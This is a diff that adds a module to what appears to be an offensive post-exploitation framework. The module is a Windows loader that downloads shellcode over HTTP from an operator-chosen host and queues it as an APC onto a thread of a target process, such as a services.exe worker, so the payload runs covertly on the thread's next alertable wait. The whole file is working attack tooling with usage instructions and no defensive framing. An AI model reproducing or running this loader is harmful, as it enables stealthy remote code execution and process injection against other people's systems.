@@ -1,0 +1,51 @@
+# inject_apc.cube - virtualized loader, APC flavor: QueueUserAPC the
+# HTTP-fetched shellcode onto an existing thread. No new thread, no
+# context rewrite: the payload runs when the target thread next enters an
+# ALERTABLE wait (SleepEx, WaitForSingleObjectEx, WSARecv notifications,
+# service/control threads...). A GUI message loop usually never goes
+# alertable - pick the thread accordingly (services.exe worker threads,
+# poll loops, ...).
+#
+# usage:
+#   runbc load.inject_apc host=198.51.100.5 port=8000 path=/sc.bin pid=1234 [tid=567]
+#   (tid omitted -> the first thread of the pid, via the Toolhelp snapshot)
+#
+# META name: inject_apc
+# META desc: QueueUserAPC the HTTP-fetched shellcode onto a thread (fires on its next alertable wait)
+# META platform: windows
+# META pack: load
+# META arg: host "HTTP server serving the shellcode" required
+# META arg: port "HTTP port" default=80
+# META arg: path "URL path of the shellcode" default=/sc.bin
+# META arg: pid "target process id" required
+# META arg: tid "target thread id (default: first thread of the pid)" default=
+
+#import job
+#import http
+#import inject
+
+job.usage = "usage: runbc load.inject_apc host=<srv> port=8000 path=/sc.bin pid=<n> [tid=<n>]"
+job.req = "host pid"
+
+def main():
+    if job.ready("windows", "FFI NET") == 0:
+        return 1
+    ia_buf = http.get(argv.get("host"), argv.get_def("port", "80"), argv.get_def("path", "/sc.bin"))
+    if ia_buf == 0:
+        print("[inject_apc] fetch failed: " + http.err)
+        return 1
+    ia_len = http.total - http.body
+    ia_pid = argv.int("pid")
+    ia_tid = argv.int("tid")
+    if ia_tid <= 0:
+        ia_tid = inject.first_tid(ia_pid)
+        if ia_tid == 0:
+            print("[inject_apc] no thread found for pid " + str(ia_pid))
+            return 1
+        print("[inject_apc] auto-picked tid " + str(ia_tid) + " of pid " + str(ia_pid))
+    if inject.apc_queue(ia_pid, ia_tid, ia_buf, http.body, ia_len) == 0:
+        return 1
+    print("___JSON___{\"type\":\"inject\",\"method\":\"apc_queue\",\"pid\":" + str(ia_pid) + ",\"tid\":" + str(ia_tid) + ",\"raddr\":" + str(inject.raddr) + ",\"bytes\":" + str(ia_len) + "}")
+    return 0
+
+main()
